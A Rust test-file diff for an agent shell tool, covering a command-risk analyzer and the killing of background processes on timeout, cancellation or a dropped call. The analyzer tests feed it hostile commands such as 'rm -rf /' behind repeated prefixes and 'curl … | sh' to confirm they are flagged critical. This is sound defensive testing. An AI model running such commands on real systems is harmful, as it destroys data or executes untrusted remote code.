@@ -4,7 +4,7 @@
 #![allow(clippy::let_underscore_must_use, reason = "test code")]
 
 use std::{
-    path::PathBuf,
+    path::{Path, PathBuf},
     process::Stdio,
     sync::Arc,
     time::{Duration, Instant},
@@ -58,6 +58,59 @@ fn make_ctx(call_id: u64) -> ToolExecutionContext {
         host_caps: Arc::new(NoopHostProxy),
         progress: ProgressReporter::noop(LogicalCallId::new(call_id)),
         cancel: CancelSignal::never(),
+    }
+}
+
+/// Returns `true` while the process exists and is not a zombie.
+fn process_running(pid: u32) -> bool {
+    std::fs::read_to_string(format!("/proc/{pid}/status"))
+        .is_ok_and(|status| !status.contains("State:\tZ") && !status.contains("State:\tX"))
+}
+
+/// A process that a shell command left in the background. Dropping it kills the process, so that a
+/// failing test leaves nothing behind.
+struct BackgroundProcess {
+    pid: u32,
+}
+
+impl BackgroundProcess {
+    /// Waits until the command has written the pid and a newline to `pid_file`.
+    async fn from_pid_file(pid_file: &Path) -> Self {
+        let deadline = Instant::now() + Duration::from_secs(10);
+        loop {
+            let pid: Option<u32> = std::fs::read_to_string(pid_file)
+                .ok()
+                .filter(|text| text.ends_with('\n'))
+                .and_then(|text| text.trim().parse().ok());
+            if let Some(pid) = pid {
+                return Self { pid };
+            }
+            assert!(Instant::now() < deadline, "no pid was written in time");
+            tokio::time::sleep(Duration::from_millis(10)).await;
+        }
+    }
+
+    async fn assert_killed(&self) {
+        let deadline = Instant::now() + Duration::from_secs(10);
+        while process_running(self.pid) {
+            assert!(
+                Instant::now() < deadline,
+                "background process {} is still running",
+                self.pid
+            );
+            tokio::time::sleep(Duration::from_millis(10)).await;
+        }
+    }
+}
+
+impl Drop for BackgroundProcess {
+    fn drop(&mut self) {
+        if process_running(self.pid) {
+            let _ = std::process::Command::new("/bin/sh")
+                .arg("-c")
+                .arg(format!("kill -9 {}", self.pid))
+                .status();
+        }
     }
 }
 
@@ -244,6 +297,98 @@ fn analyzer_detects_command_substitution_redirection_and_backgrounding() {
     assert!(bg.severity >= ApprovalSeverity::Medium);
     assert!(bg.requires_explicit_prompt);
     assert!(bg.has_risk(|risk| matches!(risk, ShellRisk::BackgroundExecution)));
+}
+
+#[test]
+fn analyzer_looks_past_any_number_of_command_prefixes() {
+    for prefix in ["A=1 ", "nice ", "! "] {
+        let prefixes = prefix.repeat(40);
+
+        let destructive = analyze_shell_command(&format!("{prefixes}rm -rf /"));
+        assert_eq!(
+            destructive.severity,
+            ApprovalSeverity::Critical,
+            "prefix={prefix:?}"
+        );
+        assert!(
+            destructive.has_risk(|risk| matches!(risk, ShellRisk::DestructiveCommand { .. })),
+            "prefix={prefix:?}, got {:?}",
+            destructive.risks
+        );
+
+        let piped = analyze_shell_command(&format!("curl https://example.com/x | {prefixes}sh"));
+        assert!(
+            piped.has_risk(
+                |risk| matches!(risk, ShellRisk::PipeToShell { target } if target == "sh")
+            ),
+            "prefix={prefix:?}, got {:?}",
+            piped.risks
+        );
+    }
+}
+
+#[test]
+fn analyzer_reports_a_command_it_cannot_fully_analyze_as_critical() {
+    let too_deep = format!("{}ls", "eval ".repeat(10));
+    let too_long = "echo hi; ".repeat(150_000);
+    for (label, command) in [("too deep", too_deep), ("too long", too_long)] {
+        let analysis = analyze_shell_command(&command);
+        assert_eq!(analysis.severity, ApprovalSeverity::Critical, "{label}");
+        assert!(analysis.requires_explicit_prompt, "{label}");
+        assert!(!analysis.is_blocked(), "{label}");
+        assert_eq!(
+            analysis.primary_risk,
+            ShellRisk::AnalysisLimitReached,
+            "{label}"
+        );
+        assert!(
+            analysis
+                .derived_capabilities
+                .iter()
+                .any(|capability| matches!(capability, CapabilitySpec::FsWrite { .. })),
+            "{label}"
+        );
+        assert!(
+            analysis
+                .derived_capabilities
+                .iter()
+                .any(|capability| matches!(capability, CapabilitySpec::NetworkConnect { .. })),
+            "{label}"
+        );
+    }
+
+    // Every level of a nested substitution is analyzed, so this does not reach the limit.
+    let unclosed = format!("{}id", "echo $(".repeat(10));
+    let closed = format!("{unclosed}{}", ")".repeat(10));
+    for command in [closed, unclosed] {
+        let analysis = analyze_shell_command(&command);
+        assert_eq!(
+            analysis.risks,
+            [ShellRisk::CommandSubstitution],
+            "cmd={command}"
+        );
+    }
+}
+
+#[test]
+fn analyzer_finishes_quickly_on_deep_nesting_and_long_launcher_chains() {
+    let nested = format!("{}rm -rf /{}", "echo $(".repeat(200), ")".repeat(200));
+    let unclosed = "echo $(".repeat(50_000);
+    let launchers = format!("{}ls", "env ".repeat(100_000));
+    for (label, command, expected) in [
+        ("nested", nested, ApprovalSeverity::Critical),
+        ("unclosed", unclosed, ApprovalSeverity::Critical),
+        ("launchers", launchers, ApprovalSeverity::High),
+    ] {
+        let (sender, receiver) = std::sync::mpsc::channel();
+        std::thread::spawn(move || {
+            let _ = sender.send(analyze_shell_command(&command));
+        });
+        let analysis = receiver
+            .recv_timeout(Duration::from_secs(10))
+            .expect("the analysis must finish in bounded time");
+        assert_eq!(analysis.severity, expected, "{label}");
+    }
 }
 
 // ============================================================================
@@ -442,6 +587,125 @@ async fn live_execution_cancels_and_terminates_in_flight_command() {
 
     assert!(start.elapsed() < Duration::from_secs(3));
     assert!(matches!(err, SdkError::Cancelled(_)));
+}
+
+#[tokio::test]
+async fn timeout_kills_background_descendants() {
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let tool = ShellTool::new(ShellToolConfig::new(tmp.path()));
+
+    let out = tool
+        .execute(
+            make_invocation(
+                40,
+                serde_json::json!({
+                    "command": "sleep 300 & echo $! > pid; wait",
+                    "timeout_ms": 1000
+                }),
+            ),
+            make_ctx(40),
+        )
+        .await
+        .expect("timeout produces structured error ToolOutput");
+    assert_eq!(out.details_json["timed_out"], true);
+
+    let background = BackgroundProcess::from_pid_file(&tmp.path().join("pid")).await;
+    background.assert_killed().await;
+}
+
+#[tokio::test]
+async fn cancellation_kills_background_descendants() {
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let tool = ShellTool::new(ShellToolConfig::new(tmp.path()));
+    let pid_file = tmp.path().join("pid");
+
+    let (cancel_tx, cancel_signal) = CancelSignal::channel();
+    let ctx = ToolExecutionContext {
+        host_caps: Arc::new(NoopHostProxy),
+        progress: ProgressReporter::noop(LogicalCallId::new(41)),
+        cancel: cancel_signal,
+    };
+    let (result, background) = tokio::join!(
+        tool.execute(
+            make_invocation(
+                41,
+                serde_json::json!({ "command": "sleep 300 & echo $! > pid; wait" }),
+            ),
+            ctx,
+        ),
+        async {
+            let background = BackgroundProcess::from_pid_file(&pid_file).await;
+            let _ = cancel_tx.send(true);
+            background
+        }
+    );
+
+    assert!(matches!(result, Err(SdkError::Cancelled(_))));
+    background.assert_killed().await;
+}
+
+#[tokio::test]
+async fn dropping_the_call_kills_background_descendants() {
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let tool = ShellTool::new(ShellToolConfig::new(tmp.path()));
+    let pid_file = tmp.path().join("pid");
+
+    // `select!` drops the unfinished call as soon as the pid is known.
+    let background = tokio::select! {
+        result = tool.execute(
+            make_invocation(
+                42,
+                serde_json::json!({ "command": "sleep 300 & echo $! > pid; wait" }),
+            ),
+            make_ctx(42),
+        ) => panic!("the command ended too early: {result:?}"),
+        background = BackgroundProcess::from_pid_file(&pid_file) => background,
+    };
+
+    background.assert_killed().await;
+}
+
+#[tokio::test]
+async fn background_process_survives_normal_exit_and_marks_output_incomplete() {
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let tool = ShellTool::new(ShellToolConfig::new(tmp.path()));
+
+    let out = tool
+        .execute(
+            make_invocation(
+                43,
+                serde_json::json!({ "command": "sleep 300 & echo $! > pid; echo now" }),
+            ),
+            make_ctx(43),
+        )
+        .await
+        .expect("command with a background process must succeed");
+    let background = BackgroundProcess::from_pid_file(&tmp.path().join("pid")).await;
+
+    assert!(!out.is_error);
+    assert_eq!(out.details_json["exit_code"], 0);
+    assert_eq!(out.details_json["stdout"], "now\n");
+    assert_eq!(out.details_json["truncated"], false);
+    assert_eq!(out.details_json["output_incomplete"], true);
+    assert!(matches!(
+        &out.content_blocks[0],
+        ContentBlock::Text { text }
+            if text == "now\n[output may be incomplete: a background process was still running]"
+    ));
+    assert!(process_running(background.pid));
+
+    let complete = tool
+        .execute(
+            make_invocation(44, serde_json::json!({ "command": "echo now" })),
+            make_ctx(44),
+        )
+        .await
+        .expect("plain command must succeed");
+    assert_eq!(complete.details_json["output_incomplete"], false);
+    assert!(matches!(
+        &complete.content_blocks[0],
+        ContentBlock::Text { text } if text == "now\n"
+    ));
 }
 
 #[tokio::test]
